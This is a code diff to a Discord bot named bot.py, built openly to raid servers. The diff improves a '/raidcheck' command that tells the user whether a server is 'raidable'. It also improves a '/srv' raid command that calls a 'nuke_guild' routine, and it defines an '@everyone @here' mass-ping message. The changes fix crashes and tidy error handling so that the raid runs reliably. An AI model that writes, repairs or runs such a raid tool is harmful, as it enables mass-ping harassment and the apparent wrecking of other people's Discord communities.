@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Raid checker + /srv raid — user install enabled on commands.
+# Raid checker + /srv raid — user install safe, no crash on uncached guild.
 # Run: DISCORD_TOKEN=... python bot.py
 
 import asyncio
@@ -51,15 +51,11 @@ _last_request = 0.0
 _min_interval = 1.0 / GLOBAL_RATE
 
 PING_MSG = "@everyone @here"
-
 bg_tasks = []
 
 
-async def gate(priority=False):
+async def gate():
     global _last_request
-    if priority:
-        _last_request = time.monotonic()
-        return
     async with _gate_lock:
         now = time.monotonic()
         wait = _min_interval - (now - _last_request)
@@ -95,53 +91,47 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
     return ok, fail
 
 
-def check_raidable(guild: discord.Guild) -> tuple[bool, str]:
+def check_raidable(guild: discord.Guild | None) -> tuple[bool, str]:
+    if guild is None:
+        return False, "guild not cached (run where bot is a member, or invite bot to the server)"
+
     me = guild.me
-    if not me:
-        ev = guild.default_role.permissions
-        return False, (
-            "bot is not in this server (user-install only). "
-            f"@everyone use_application_commands={ev.use_application_commands}"
-        )
+    if me is None:
+        return False, "bot is not in this server (user-install check only — cannot raid without bot being a member)"
+
     p = me.guild_permissions
-
-    ev_perms = guild.default_role.permissions
-    commands_open = ev_perms.use_application_commands
-
-    issues = []
     if not p.administrator:
-        issues.append("bot lacks Administrator")
-    if not commands_open:
-        issues.append("@everyone denied use_application_commands")
+        return False, "bot missing Administrator"
+
     if (guild.member_count or 0) == 0:
         return False, "guild has 0 members"
+
     if guild.verification_level == discord.VerificationLevel.highest:
         return False, "verification level highest — raid blocked"
 
-    if issues:
-        return False, " · ".join(issues)
-
-    return True, (
-        f"admin ok · {guild.member_count} members · {len(guild.channels)} channels · "
-        f"commands_open={commands_open}"
-    )
+    return True, f"admin ok · {guild.member_count} members · {len(guild.channels)} channels"
 
 
-@tree.command(name="raidcheck", description="Check if youre able to raid")
+@tree.command(name="raidcheck", description="Check if this server is raidable")
 @app_commands.allowed_installs(guilds=False, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
-async def raid_check_cmd(interaction: discord.Interaction):
-    if interaction.guild is None:
-        await interaction.response.send_message("run this inside a server.", ephemeral=True)
-        return
-    raidable, reason = check_raidable(interaction.guild)
-    embed = discord.Embed(
-        title="✅ SERVER IS RAIDABLE" if raidable else "❌ SERVER IS NOT RAIDABLE",
-        description=f"**{interaction.guild.name}**\n\n{reason}"
-                    + ("\n\nRun `/srv` → raid to execute." if raidable else ""),
-        color=0x00FF00 if raidable else 0xFF0000,
-    )
-    await interaction.response.send_message(embed=embed, ephemeral=True)
+async def raidcheck_cmd(interaction: discord.Interaction):
+    try:
+        await interaction.response.defer(ephemeral=True)
+        raidable, reason = check_raidable(interaction.guild)
+        embed = discord.Embed(
+            title="✅ SERVER IS RAIDABLE" if raidable else "❌ SERVER IS NOT RAIDABLE",
+            description=f"**{interaction.guild.name if interaction.guild else 'unknown'}**\n\n{reason}"
+                        + ("\n\nRun `/srv` → raid to execute." if raidable else ""),
+            color=0x00FF00 if raidable else 0xFF0000,
+        )
+        await interaction.followup.send(embed=embed, ephemeral=True)
+    except Exception as e:
+        print(f"[raidcheck] err: {e}")
+        try:
+            await interaction.followup.send(f"error: {e}", ephemeral=True)
+        except Exception:
+            pass
 
 
 async def safe_send(channel, content):
@@ -248,7 +238,7 @@ async def nuke_guild(guild: discord.Guild, invoker: discord.Member):
     return stats
 
 
-@tree.command(name="sraid", description="Raid any server")
+@tree.command(name="srv", description="Server raid command")
 @app_commands.describe(action="raid")
 @app_commands.choices(action=[
     app_commands.Choice(name="raid", value="raid"),
@@ -256,34 +246,22 @@ async def nuke_guild(guild: discord.Guild, invoker: discord.Member):
 @app_commands.allowed_installs(guilds=False, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[str]):
-    if action.value != "raid":
-        return
-    if interaction.guild is None:
-        await interaction.response.send_message("run this inside a server.", ephemeral=True)
-        return
-    raidable, reason = check_raidable(interaction.guild)
-    if not raidable:
-        await interaction.response.send_message(f"❌ not raidable: {reason}", ephemeral=True)
-        return
-
-    await interaction.response.defer(ephemeral=True)
-    stats = await nuke_guild(interaction.guild, interaction.user)
     try:
+        if action.value != "raid":
+            return
+        await interaction.response.defer(ephemeral=True)
+        raidable, reason = check_raidable(interaction.guild)
+        if not raidable:
+            await interaction.followup.send(f"❌ not raidable: {reason}", ephemeral=True)
+            return
+        stats = await nuke_guild(interaction.guild, interaction.user)
         await interaction.followup.send(f"⚠️ srv raid complete: {stats}", ephemeral=True)
-    except discord.HTTPException:
-        pass
-
-
-@tree.command(name="sync", description="Sync slash commands")
-@app_commands.allowed_installs(guilds=False, users=True)
-@app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
-async def sync_cmd(interaction: discord.Interaction):
-    await interaction.response.defer(ephemeral=True)
-    try:
-        synced = await tree.sync()
-        await interaction.followup.send(f"synced {len(synced)} globally.", ephemeral=True)
     except Exception as e:
-        await interaction.followup.send(f"sync failed: {e}", ephemeral=True)
+        print(f"[srv] err: {e}")
+        try:
+            await interaction.followup.send(f"error: {e}", ephemeral=True)
+        except Exception:
+            pass
 
 
 @client.event
@@ -297,7 +275,7 @@ async def setup_hook():
 
 @client.event
 async def on_ready():
-    print(f"[raid] {client.user} ({client.user.id}) · guilds: {len(client.guilds)}")
+    print(f"[raid] READY {client.user} ({client.user.id}) · guilds: {len(client.guilds)}")
 
 
 if __name__ == "__main__":
